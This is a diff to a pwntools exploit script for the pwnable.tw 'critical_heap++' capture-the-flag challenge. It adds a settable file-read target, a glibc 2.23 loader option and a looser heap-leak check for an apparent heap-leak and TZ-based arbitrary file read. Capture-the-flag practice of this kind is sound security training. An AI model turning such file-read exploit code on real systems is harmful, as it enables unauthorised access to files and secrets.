@@ -13,13 +13,27 @@ libc = ELF(str(ROOT / 'libc_64.so.6'), checksec=False)
 
 HOST = args.HOST or "chall.pwnable.tw"
 PORT = int(args.PORT or 10500)
+REMOTE_TARGET = b"/home/critical_heap++/flag"
+TARGET = args.FILE.encode() if args.FILE else (
+    REMOTE_TARGET if len(argv) >= 2 and argv[1] == "-r" else b"/etc/hostname"
+)
 
 def connect():
     if len(argv) >= 2 and argv[1] == "-r":
         return remote(HOST, PORT)
-    # The bundled libc is the remote reference.  Do not force-preload it here:
-    # some host loaders reject this old glibc before the binary reaches main.
-    return process(binary.path, env={'LD_PRELOAD': 'libc_64.so.6'})
+    # The exploit's heap offsets target glibc 2.23.  If a compatible dynamic
+    # loader is available, pass it as LOADER=/path/to/ld-linux-x86-64.so.2.
+    loader = args.LOADER
+    if loader:
+        return process(
+            [loader, "--library-path", str(ROOT), str(binary.path)],
+            env={},
+        )
+    log.warning(
+        "local mode uses the host libc; "
+        "use -r or LOADER=... for the glibc-2.23 exploit offsets"
+    )
+    return process(binary.path, env={})
 
 
 p = connect()
@@ -120,9 +134,10 @@ def leak_heap():
         raise SystemExit(1)
     leak = u64(leak_bytes)
     heap_base = leak - 0x50
-    # The challenge uses a low 32-bit heap mapping.  Reject a false leak
-    # before using it to form the TZ/file-read target.
-    if heap_base < 0x400000 or heap_base > 0x10000000 or heap_base & 0xfff:
+    # Reject a false leak before using it to form the TZ/file-read target.
+    # The remote service uses a low mapping, but local ASLR may place the
+    # heap considerably higher (still in canonical user space).
+    if heap_base < 0x400000 or heap_base >= 0x800000000000 or heap_base & 0xfff:
         raise RuntimeError(f"invalid heap leak: {leak:#x}")
     log.success("heap base: %#x", heap_base)
     return heap_base
@@ -139,7 +154,7 @@ def read_flag(heap_base):
     p.sendlineafter(b"Give me a name for the system heap :", b"TZ")
     p.sendlineafter(
         b"Give me a value for this name :",
-        b"/home/critical_heap++/flag",
+        TARGET,
     )
     p.sendlineafter(b"Your choice :", b"5")
 
